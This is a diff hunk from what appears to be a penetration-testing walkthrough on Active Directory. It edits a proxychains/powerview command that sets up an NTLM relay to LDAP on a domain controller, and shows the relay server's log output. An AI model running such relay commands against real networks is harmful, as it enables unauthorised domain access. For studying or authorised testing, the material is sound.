@@ -105,7 +105,7 @@ nt authority\system
 - The result, you successfully authenticate to `DC`
 
 ```cs
-└─# proxychains4 -q powerview 10.10.10.10 --relay --relay-port 80 --use-ldap
+└─# proxychains4 -q powerview 10.10.10.10 --relay --relay-host 0.0.0.0 --relay-port 80 --use-ldap
 [2024-02-03 04:09:02] Setting up HTTP Server on port 80
 [2024-02-03 04:09:19] HTTPD(81): Client requested path: /abc
 [2024-02-03 04:09:19] HTTPD(81): Client requested path: /abc
